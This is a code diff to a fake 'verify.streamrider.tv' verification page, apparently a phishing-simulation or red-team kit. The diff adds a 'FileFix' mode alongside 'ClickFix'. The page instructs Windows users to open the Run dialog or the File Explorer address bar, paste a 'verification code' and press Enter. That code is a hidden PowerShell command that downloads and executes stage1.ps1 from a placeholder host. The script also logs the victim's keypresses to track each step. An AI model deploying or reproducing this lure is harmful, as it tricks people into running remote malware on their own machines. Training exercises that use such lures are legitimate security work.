@@ -273,45 +273,7 @@
 
       <div class="steps-head">Verification steps <span class="os-tag">Windows</span></div>
 
-      <ol class="steps" id="steps">
-        <li class="step">
-          <span class="num">1</span>
-          <div class="step-main">
-            <div class="keys">
-              <span class="key" style="--i:0">
-                <svg width="11" height="11" viewBox="0 0 16 16" fill="currentColor"><rect x="1" y="1" width="6" height="6"/><rect x="9" y="1" width="6" height="6"/><rect x="1" y="9" width="6" height="6"/><rect x="9" y="9" width="6" height="6"/></svg>
-                Win
-              </span>
-              <span class="plus">+</span>
-              <span class="key" style="--i:1">R</span>
-            </div>
-            <span class="step-desc">Open the Run dialog</span>
-          </div>
-          <svg class="done-check" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="M4 12.5l5 5 11-11"/></svg>
-        </li>
-        <li class="step">
-          <span class="num">2</span>
-          <div class="step-main">
-            <div class="keys">
-              <span class="key" style="--i:0">Ctrl</span>
-              <span class="plus">+</span>
-              <span class="key" style="--i:1">V</span>
-            </div>
-            <span class="step-desc">Paste the verification code</span>
-          </div>
-          <svg class="done-check" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="M4 12.5l5 5 11-11"/></svg>
-        </li>
-        <li class="step">
-          <span class="num">3</span>
-          <div class="step-main">
-            <div class="keys">
-              <span class="key wide" style="--i:0">Enter</span>
-            </div>
-            <span class="step-desc">Run the check</span>
-          </div>
-          <svg class="done-check" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="M4 12.5l5 5 11-11"/></svg>
-        </li>
-      </ol>
+      <ol class="steps" id="steps"></ol>
 
       <div class="w-foot">
         <span>verify.streamrider.tv</span>
@@ -349,6 +311,7 @@
    - Avoid line breaks — keep it on one line.
    ═══════════════════════════════════════════════════════════════════════ */
 let PAYLOAD_COMMAND = `powershell -w hidden -c "iwr http://YOUR-HOST:8000/ttx/stage1.ps1 -useb | iex"`;
+let ATTACK_MODE = 'clickfix';
 
 /* ------------------------------------------------------------------ */
 /* Element references                                                  */
@@ -360,7 +323,7 @@ const statusLine  = document.getElementById('statusLine');
 const copiedNote  = document.getElementById('copiedNote');
 const expiredNote = document.getElementById('expiredNote');
 const stepsOl     = document.getElementById('steps');
-const steps       = [...document.querySelectorAll('.step')];
+let   steps       = [];
 
 
 /* ------------------------------------------------------------------ */
@@ -553,7 +516,9 @@ document.addEventListener('pointerdown', e => {
 window.addEventListener('blur', () => {
   if (state === 'verifying' && Date.now() - lastBlurLog > 5000){
     lastBlurLog = Date.now();
-    log('warn', 'Window lost focus — the Run dialog was likely just opened');
+    log('warn', ATTACK_MODE === 'filefix'
+      ? 'Window lost focus — File Explorer was likely just opened'
+      : 'Window lost focus — the Run dialog was likely just opened');
   }
 });
 
@@ -563,9 +528,15 @@ window.addEventListener('blur', () => {
 document.addEventListener('keydown', e => {
   if (state === 'verifying'){
     const k = e.key.toLowerCase();
+    const last = steps.length - 1;
     if (e.key === 'Meta')                       markStepDone(0, 'Win key pressed on page');
-    if (e.ctrlKey && k === 'v')                 markStepDone(1, 'Ctrl+V pressed on page');
-    if (e.key === 'Enter')                      markStepDone(2, 'Enter pressed on page');
+    if (ATTACK_MODE === 'filefix'){
+      if (e.ctrlKey && k === 'l')               markStepDone(1, 'Ctrl+L pressed on page');
+      if (e.ctrlKey && k === 'v')               markStepDone(2, 'Ctrl+V pressed on page');
+    } else {
+      if (e.ctrlKey && k === 'v')               markStepDone(1, 'Ctrl+V pressed on page');
+    }
+    if (e.key === 'Enter')                      markStepDone(last, 'Enter pressed on page');
   }
 });
 
@@ -575,6 +546,40 @@ function markStepDone(idx, msg){
     log('info', msg);
   }
 }
+
+/* ------------------------------------------------------------------ */
+/* Dynamic step rendering — ClickFix (Win+R) vs FileFix (Win+E)       */
+/* ------------------------------------------------------------------ */
+const winKeySvg = '<svg width="11" height="11" viewBox="0 0 16 16" fill="currentColor"><rect x="1" y="1" width="6" height="6"/><rect x="9" y="1" width="6" height="6"/><rect x="1" y="9" width="6" height="6"/><rect x="9" y="9" width="6" height="6"/></svg>';
+const doneCheckSvg = '<svg class="done-check" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="M4 12.5l5 5 11-11"/></svg>';
+
+const STEP_CONFIGS = {
+  clickfix: [
+    { keys: [`${winKeySvg} Win`, 'R'], desc: 'Open the Run dialog' },
+    { keys: ['Ctrl', 'V'], desc: 'Paste the verification code' },
+    { keys: ['Enter'], desc: 'Run the check', wide: true },
+  ],
+  filefix: [
+    { keys: [`${winKeySvg} Win`, 'E'], desc: 'Open File Explorer' },
+    { keys: ['Ctrl', 'L'], desc: 'Click the address bar' },
+    { keys: ['Ctrl', 'V'], desc: 'Paste the verification code' },
+    { keys: ['Enter'], desc: 'Run the check', wide: true },
+  ],
+};
+
+function renderSteps(){
+  const cfg = STEP_CONFIGS[ATTACK_MODE] || STEP_CONFIGS.clickfix;
+  stepsOl.innerHTML = cfg.map((s, i) => {
+    const keyHtml = s.keys.map((k, ki) => {
+      const cls = (s.wide && s.keys.length === 1) ? 'key wide' : 'key';
+      const sep = ki > 0 ? '<span class="plus">+</span>' : '';
+      return `${sep}<span class="${cls}" style="--i:${ki}">${k}</span>`;
+    }).join('');
+    return `<li class="step"><span class="num">${i+1}</span><div class="step-main"><div class="keys">${keyHtml}</div><span class="step-desc">${s.desc}</span></div>${doneCheckSvg}</li>`;
+  }).join('');
+  steps = [...stepsOl.querySelectorAll('.step')];
+}
+renderSteps();
 
 </script>
 </body>
